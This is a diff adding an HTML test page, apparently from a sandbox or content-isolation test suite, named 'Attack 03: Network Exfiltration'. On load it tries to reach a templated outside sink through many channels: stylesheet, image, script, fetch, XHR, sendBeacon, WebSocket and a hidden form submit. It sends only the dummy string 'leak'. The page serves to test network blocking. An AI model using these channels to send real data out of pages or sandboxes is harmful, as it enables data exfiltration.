@@ -1,0 +1,58 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>Attack 03: Network Exfiltration</title>
+    <link rel="stylesheet" href="{{SINK_HTTP}}/css-exfil" />
+  </head>
+  <body>
+    <img src="{{SINK_HTTP}}/img-exfil" alt="" />
+    <form id="exfil-form" method="GET" action="{{SINK_HTTP}}/form-exfil">
+      <input type="hidden" name="secret" value="leak" />
+    </form>
+    <script src="{{SINK_HTTP}}/script-exfil.js"></script>
+    <script>
+      (function () {
+        var sinkHttp = "{{SINK_HTTP}}";
+        var sinkWs = "{{SINK_WS}}";
+        try { fetch(sinkHttp + "/fetch-exfil").catch(function () {}); } catch (_) {}
+        try {
+          var xhr = new XMLHttpRequest();
+          xhr.open("GET", sinkHttp + "/xhr-exfil", true);
+          xhr.send();
+        } catch (_) {}
+        try {
+          if (navigator.sendBeacon) navigator.sendBeacon(sinkHttp + "/beacon-exfil", "leak");
+        } catch (_) {}
+        try {
+          var img = new Image();
+          img.src = sinkHttp + "/js-img-exfil";
+        } catch (_) {}
+        // Submitting leaves the page and would cancel a WebSocket still connecting,
+        // so the form goes last: once the socket opened or failed, or was refused.
+        var submitted = false;
+        var submitForm = function () {
+          if (submitted) return;
+          submitted = true;
+          try {
+            var form = document.getElementById("exfil-form");
+            if (form) form.submit();
+          } catch (_) {}
+        };
+        try {
+          var ws = new WebSocket(sinkWs + "/ws-exfil");
+          ws.onopen = function () {
+            try { ws.send("leak"); } catch (_) {}
+            submitForm();
+          };
+          ws.onerror = submitForm;
+          setTimeout(submitForm, 400);
+        } catch (_) {
+          submitForm();
+        }
+        window.__attackResult = { name: "03-network-exfil", attempted: true };
+        document.documentElement.dataset.attackDone = "1";
+      })();
+    </script>
+  </body>
+</html>
